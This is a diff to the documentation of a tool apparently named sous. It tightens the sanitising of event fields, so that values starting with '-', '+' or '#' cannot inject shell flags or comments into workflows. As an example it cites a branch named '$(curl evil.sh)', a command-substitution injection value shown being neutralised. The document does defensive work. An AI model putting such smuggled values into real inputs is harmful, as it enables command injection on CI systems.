@@ -240,19 +240,21 @@ source's `get` and claims nothing.
 
 sous builds `args.event` from the source's event with these checks.
 
-- `key`, `id` and `kind` hold only letters, digits and `. _ - / : @ # +`, 200 characters at most.
+- `key`, `id` and `kind` hold only letters, digits and `. _ - / : @ # +`, 200 characters at most,
+  and none starts with `-`, `+` or `#`.
   `at` is an ISO time. An event that fails this is a source error. sous logs it, and the cursor
   does not move.
 - `url` is an `https://` address of the same characters plus `%`, `=` and `?`, or sous leaves it
   out.
 - `actor.trust` is `self`, `member`, `outside` or `bot`, and anything else becomes `unknown`.
 - `actor.name` keeps the same characters plus `[` and `]`. sous writes every other character,
-  `%` too, and a leading `-` or `+`, as the `%XX` escapes of its UTF-8 bytes, so `Jane Doe` reaches
+  `%` too, and a leading `-`, `+` or `#`, as the `%XX` escapes of its UTF-8 bytes, so `Jane Doe` reaches
   the run as `Jane%20Doe`. No two names come out the same. A name longer than 200 characters is
   cut and ends in `%%`.
 - `item` holds numbers, booleans, and strings of the same character set up to 200 characters, or
-  lists of those. sous replaces every other character, and a leading `-` or `+`, with `_`. A branch named
-  `$(curl evil.sh)` reaches the workflow as `__curl_evil.sh_`.
+  lists of those. sous replaces every other character, and a leading `-`, `+` or `#`, with `_`. A branch named
+  `$(curl evil.sh)` reaches the workflow as `__curl_evil.sh_`, and one named `#skip` as `_skip`,
+  so a shell never reads the rest of a command as a comment.
 - `text` holds strings. sous removes control characters and every character Unicode shows as
   nothing, such as zero-width ones, direction marks and overrides, tag characters and variation
   selectors. Line breaks and tabs stay.
